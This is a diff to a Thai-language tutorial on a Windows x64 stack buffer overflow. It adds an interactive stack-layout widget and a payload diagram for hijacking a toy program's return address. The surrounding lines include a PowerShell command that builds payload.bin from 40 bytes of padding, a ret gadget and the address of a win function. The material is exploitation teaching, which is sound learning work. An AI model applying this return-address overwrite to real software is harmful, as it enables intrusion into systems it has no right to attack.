@@ -96,6 +96,28 @@ rsp+0x40 | (padding 8 bytes)
 ! rsp+0x48 | Return Address | กลับไปที่ main
 ```
 
+ลองพิมพ์เล่นดูก่อนก็ได้ครับ ว่าต้องยาวแค่ไหนถึงจะล้นไปถึง `Return Address`
+
+```memory
+id: try-bof
+title: ลองล้นเอง
+input: buff[0:8] .. หลัง ret | พิมพ์อะไรก็ได้ หรือเลื่อนแถบ
+size: 32
+via: scanf
+when: หลัง ret = 0x140001000 | `ret` gadget 1 ตัว แล้วตามด้วย `win` แบบนี้ `calc` เด้งแน่นอน #green
+when: ret = 0x140001000 | กระโดดไป `win` ได้แล้ว แต่ Stack ไม่ align โปรแกรมจะพังก่อน `calc` เด้ง (เดี๋ยวมีอธิบายด้านล่าง) #gold
+when: ret changed | `ret` ไม่ใช่ address เดิมแล้ว ตอน `ret` โปรแกรมจะ crash #red
+when: length > 32 | ล้นออกจาก `buff` แล้ว แต่ยังไม่ถึง `ret` #gold
+[Stack]
+buff[0:8]   | 00 00 00 00 00 00 00 00
+buff[8:16]  | 00 00 00 00 00 00 00 00
+buff[16:24] | 00 00 00 00 00 00 00 00
+buff[24:32] | 00 00 00 00 00 00 00 00
+padding     | 00 00 00 00 00 00 00 00
+ret         | 0x00000001400010a6 | กลับไปที่ main
+หลัง ret     | 00 00 00 00 00 00 00 00 | Stack ของ main
+```
+
 ## ลองใส่ input ปกติดูก่อน
 
 แค่ทฤษฎีเฉย ๆ อาจจะไม่เห็นภาพ เรามาดูของจริงกันดีกว่าครับ
@@ -155,6 +177,15 @@ address ของ `win` ถามจาก `WinDbg` ได้เลย
 $ret = 0x77,0x10,0x00,0x40,0x01,0x00,0x00,0x00   # 0x140001077: ret
 $win = 0x00,0x10,0x00,0x40,0x01,0x00,0x00,0x00   # 0x140001000: win
 [IO.File]::WriteAllBytes("C:\pwn\payload.bin", [byte[]]((,0x41*40) + $ret + $win + 0x0a))
+```
+
+```payload title="payload.bin"
+mark: 40 = return address
+into: try-bof
+"A" * 40 | padding #dim
+p64(0x140001077) | `ret` #gold
+p64(0x140001000) | `win` #red
+"\n" | ขึ้นบรรทัดใหม่
 ```
 
 อย่าลืมเขียน address เป็น **little endian** เหมือนเดิมนะครับ
